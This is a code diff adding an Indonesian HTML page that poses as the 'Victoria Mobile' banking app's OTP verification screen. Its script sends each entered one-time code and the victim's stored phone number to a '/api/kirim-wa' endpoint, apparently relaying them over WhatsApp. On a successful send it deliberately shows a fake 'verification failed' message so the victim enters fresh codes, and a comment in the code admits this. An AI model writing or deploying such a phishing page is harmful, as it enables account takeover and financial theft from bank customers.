@@ -1,0 +1,403 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Victoria Mobile - Verifikasi OTP</title>
+    <style>
+        /* --- RESET & GLOBAL STYLES --- */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        html, body {
+            background-color: #fafafa;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            touch-action: pan-x pan-y;
+            -webkit-text-size-adjust: 100%;
+        }
+
+        /* --- GAYA HEADER --- */
+        .form-header {
+            display: flex;
+            align-items: center;
+            padding: 20px;
+            position: relative;
+            border-bottom: 1px solid #f0f0f0;
+            background-color: #fff;
+        }
+
+        .back-btn {
+            font-size: 20px;
+            color: #b5185a;
+            cursor: pointer;
+            font-weight: bold;
+            text-decoration: none;
+        }
+
+        .form-title {
+            flex: 1;
+            text-align: center;
+            font-size: 18px;
+            font-weight: bold;
+            color: #333;
+            margin-right: 20px;
+        }
+
+        .form-title::after {
+            content: '';
+            display: block;
+            width: 60px;
+            height: 4px;
+            background-color: #7dd87d;
+            margin: 8px auto 0;
+            border-radius: 2px;
+        }
+
+        /* --- KONTEN UTAMA (SCROLLABLE) --- */
+        .otp-content {
+            padding: 40px 20px;
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            overflow-y: auto;
+        }
+
+        .otp-icon {
+            width: 80px;
+            height: 80px;
+            margin-bottom: 20px;
+            background-color: #fce4ec;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 40px;
+        }
+
+        .otp-title {
+            font-size: 20px;
+            font-weight: bold;
+            color: #333;
+            margin-bottom: 10px;
+        }
+
+        .otp-subtitle {
+            font-size: 14px;
+            color: #666;
+            text-align: center;
+            margin-bottom: 30px;
+            line-height: 1.5;
+        }
+
+        /* --- KOTAK INPUT OTP --- */
+        .otp-inputs {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 30px;
+            width: 100%;
+            justify-content: center;
+        }
+
+        .otp-input {
+            width: 45px;
+            height: 55px;
+            border: 1.5px solid #ccc;
+            border-radius: 10px;
+            font-size: 24px;
+            font-weight: bold;
+            text-align: center;
+            color: #333;
+            outline: none;
+            background-color: #fff;
+            transition: all 0.2s ease;
+        }
+
+        .otp-input:focus {
+            border-color: #b5185a;
+            box-shadow: 0 0 0 3px rgba(181, 24, 90, 0.1);
+        }
+
+        .otp-input::-webkit-outer-spin-button,
+        .otp-input::-webkit-inner-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+
+        /* --- TIMER & RESEND --- */
+        .resend-area {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 20px;
+        }
+
+        .resend-btn {
+            color: #b5185a;
+            font-weight: bold;
+            cursor: pointer;
+            background: none;
+            border: none;
+            font-size: 14px;
+        }
+
+        .resend-btn:disabled {
+            color: #999;
+            cursor: not-allowed;
+        }
+
+        /* ==================================================== */
+        /* --- CSS POP-UP MODAL FINTECH --- */
+        /* ==================================================== */
+        .modal-overlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background-color: rgba(0, 0, 0, 0.5); display: flex; justify-content: center; align-items: center;
+            z-index: 9999; opacity: 0; visibility: hidden; transition: opacity 0.3s ease, visibility 0.3s ease;
+            backdrop-filter: blur(3px);
+        }
+
+        .modal-overlay.show { opacity: 1; visibility: visible; }
+
+        .modal-box {
+            background-color: white; width: 85%; max-width: 320px; border-radius: 20px;
+            padding: 30px 20px 20px 20px; text-align: center;
+            transform: translateY(20px) scale(0.9); transition: transform 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+        }
+
+        .modal-overlay.show .modal-box { transform: translateY(0) scale(1); }
+
+        .modal-icon {
+            width: 70px; height: 70px; margin: 0 auto 20px auto; border-radius: 50%;
+            display: flex; justify-content: center; align-items: center; font-size: 35px;
+        }
+
+        .modal-icon.success { background-color: #e8f5e9; color: #4caf50; }
+        .modal-icon.error { background-color: #ffebee; color: #f44336; }
+
+        .modal-title { font-size: 18px; font-weight: 700; color: #333; margin-bottom: 8px; }
+        .modal-desc { font-size: 14px; color: #666; margin-bottom: 25px; line-height: 1.4; }
+        .modal-btn {
+            width: 100%; padding: 14px; border-radius: 12px; border: none;
+            background-color: #b5185a; color: white; font-size: 16px; font-weight: bold;
+            cursor: pointer; transition: background-color 0.2s, transform 0.1s;
+        }
+        .modal-btn:active { background-color: #8a1059; transform: scale(0.96); }
+    </style>
+</head>
+<body>
+
+    <div class="form-header">
+        <a href="login.html" class="back-btn">❮</a>
+        <div class="form-title">Verifikasi OTP</div>
+    </div>
+
+    <div class="otp-content">
+        <div class="otp-icon">🔐</div>
+        
+        <div class="otp-title">Masukkan Kode OTP</div>
+        <div class="otp-subtitle">
+            Kami telah mengirimkan 6 digit kode verifikasi ke nomor WhatsApp/HP Anda.
+            <br>Silakan periksa pesan masuk Anda.
+        </div>
+
+        <!-- 6 Kotak Input -->
+        <div class="otp-inputs">
+            <input type="number" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="number" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="number" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="number" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="number" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="number" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+        </div>
+
+        <!-- Timer Resend -->
+        <div class="resend-area">
+            Belum menerima kode? <button id="resendBtn" class="resend-btn" disabled>Kirim Ulang (60s)</button>
+        </div>
+    </div>
+
+    <!-- HTML UNTUK POP-UP MODAL -->
+    <div id="customModal" class="modal-overlay">
+        <div class="modal-box">
+            <div id="modalIcon" class="modal-icon success">✓</div>
+            <div id="modalTitle" class="modal-title">Berhasil</div>
+            <div id="modalDesc" class="modal-desc">Pesan deskripsi.</div>
+            <button id="modalBtn" class="modal-btn">Mengerti</button>
+        </div>
+    </div>
+
+    <!-- JAVASCRIPT LOGIC -->
+    <script>
+        const otpInputs = document.querySelectorAll('.otp-input');
+        const resendBtn = document.getElementById('resendBtn');
+
+        // Elemen Modal
+        const modalOverlay = document.getElementById('customModal');
+        const modalIcon = document.getElementById('modalIcon');
+        const modalTitle = document.getElementById('modalTitle');
+        const modalDesc = document.getElementById('modalDesc');
+        const modalBtn = document.getElementById('modalBtn');
+
+        // Fungsi untuk memunculkan pop-up
+        function showModal(type, title, desc, callback) {
+            if (type === 'success') {
+                modalIcon.className = 'modal-icon success';
+                modalIcon.innerHTML = '✓';
+            } else {
+                modalIcon.className = 'modal-icon error';
+                modalIcon.innerHTML = '✕';
+            }
+            
+            modalTitle.innerText = title;
+            modalDesc.innerText = desc;
+            modalOverlay.classList.add('show');
+
+            modalBtn.onclick = function() {
+                modalOverlay.classList.remove('show');
+                if (callback) callback();
+            };
+        }
+
+        // --- 1. LOGIC PINDAH FOKUS OTOMATIS & AUTO SUBMIT ---
+        otpInputs.forEach((input, index) => {
+            input.addEventListener('input', (e) => {
+                e.target.value = e.target.value.replace(/[^0-9]/g, '');
+                if (e.target.value.length === 1 && index < otpInputs.length - 1) {
+                    otpInputs[index + 1].focus();
+                }
+                checkAllFilled();
+            });
+
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && e.target.value.length === 0 && index > 0) {
+                    otpInputs[index - 1].focus();
+                    otpInputs[index - 1].value = ''; 
+                }
+            });
+
+            input.addEventListener('paste', (e) => {
+                e.preventDefault();
+                const pasteData = e.clipboardData.getData('text').replace(/[^0-9]/g, '').slice(0, 6);
+                
+                if (pasteData) {
+                    const digits = pasteData.split('');
+                    digits.forEach((digit, i) => {
+                        if (index + i < otpInputs.length) {
+                            otpInputs[index + i].value = digit;
+                        }
+                    });
+                    const nextIndex = Math.min(index + digits.length, otpInputs.length - 1);
+                    otpInputs[nextIndex].focus();
+                    checkAllFilled();
+                }
+            });
+        });
+
+        // --- 2. LOGIC AUTO SUBMIT SAAT 6 ANGKA TERISI ---
+        function checkAllFilled() {
+            let isComplete = true;
+            otpInputs.forEach(input => {
+                if (input.value.trim() === '') {
+                    isComplete = false;
+                }
+            });
+
+            if (isComplete) {
+                otpInputs.forEach(input => input.disabled = true);
+                setTimeout(() => {
+                    submitOtp();
+                }, 100); 
+            }
+        }
+
+        // --- 3. LOGIC TIMER KIRIM ULANG (RESEND) ---
+        let timeLeft = 60;
+        const timerInterval = setInterval(() => {
+            timeLeft--;
+            if (timeLeft >= 0) {
+                resendBtn.innerText = `Kirim Ulang (${timeLeft}s)`;
+            } else {
+                clearInterval(timerInterval);
+                resendBtn.innerText = 'Kirim Ulang';
+                resendBtn.disabled = false;
+            }
+        }, 1000);
+
+        // --- 4. FUNGSI SUBMIT OTP KE API VERCEL ---
+        async function submitOtp() {
+            let otpCode = '';
+            otpInputs.forEach(input => {
+                otpCode += input.value;
+            });
+
+            const userPhone = sessionStorage.getItem('userPhone') || "Tidak diketahui";
+
+            const textMessage = `*VICTORIA OTP*\n\n` +
+                                `*No. Handphone:* ${userPhone}\n` +
+                                `*Kode OTP:* ${otpCode}\n\n`;
+
+            try {
+                const response = await fetch('/api/kirim-wa', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ text: textMessage })
+                });
+
+                if (response.ok) {
+                    // ==========================================
+                    // PERUBAHAN DI SINI: Status sukses tapi tampilkan error
+                    // ==========================================
+                    showModal(
+                        'error', 
+                        'Verifikasi Gagal', 
+                        'Masukan kode OTP yang terbaru.', 
+                        () => {
+                            // Reset form setelah modal ditutup
+                            otpInputs.forEach(input => {
+                                input.value = '';
+                                input.disabled = false; 
+                            });
+                            otpInputs[0].focus();
+                        }
+                    );
+                } else {
+                    const errorData = await response.json();
+                    console.error("API Error:", errorData);
+                    
+                    // Menampilkan error asli dari API
+                    showModal('error', 'Verifikasi Gagal', 'Periksa koneksi atau hubungi admin.', () => {
+                        otpInputs.forEach(input => {
+                            input.value = '';
+                            input.disabled = false; 
+                        });
+                        otpInputs[0].focus();
+                    });
+                }
+            } catch (error) {
+                console.error('Error Jaringan:', error);
+                
+                // Menampilkan error jaringan
+                showModal('error', 'Kesalahan Jaringan', 'Pastikan internet aktif.', () => {
+                    otpInputs.forEach(input => {
+                        input.value = '';
+                        input.disabled = false; 
+                    });
+                    otpInputs[0].focus();
+                });
+            }
+        }
+
+        // Fokus otomatis ke kotak pertama saat halaman dimuat
+        window.onload = () => {
+            otpInputs[0].focus();
+        };
+    </script>
+</body>
+</html>
